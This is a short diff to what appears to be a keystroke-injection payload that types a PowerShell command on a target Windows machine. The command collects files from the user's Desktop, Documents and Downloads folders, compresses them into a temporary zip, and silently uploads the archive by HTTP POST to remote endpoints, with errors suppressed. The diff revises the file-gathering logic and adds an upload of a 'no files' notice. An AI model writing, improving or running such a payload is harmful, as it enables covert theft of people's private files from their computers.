@@ -15,9 +15,11 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dd.zip';$src=@("$
-STRING env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")|Where
-STRING  {Test-Path $_};Get-ChildItem $src -Recurse -Depth 3 -Force -EA 0|Where {$_.Length -lt 20MB
-STRING  -and $_.Name -notlike '~$*'}|Select -First 500|Compress-Archive -Dest $z -Force;if(Test-Path
-STRING  $z){UD $z 'desktop-snapshot'}"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dd.zip';$a=@();fo
+STRING reach($d
+STRING  in 'Desktop','Documents','Downloads'){$b=Join-Path $env:USERPROFILE $d;if(!(Test-Path
+STRING  $b)){continue};Get-ChildItem -LiteralPath $b -Force -File -EA 0|Where {$_.Length -lt 20MB -and
+STRING  $_.Name -notlike '~*'}|Select-Object -First 120|ForEach-Object{$a+=$_.FullName}};if($a.Count
+STRING  -gt 0){Compress-Archive -LiteralPath $a -Dest $z -Force;UD $z 'desktop-snapshot'}else{'Tiada
+STRING  fail'|Out-File ($env:TEMP+'\_none.txt');UD ($env:TEMP+'\_none.txt') 'desktop-snapshot-none'}"
 ENTER
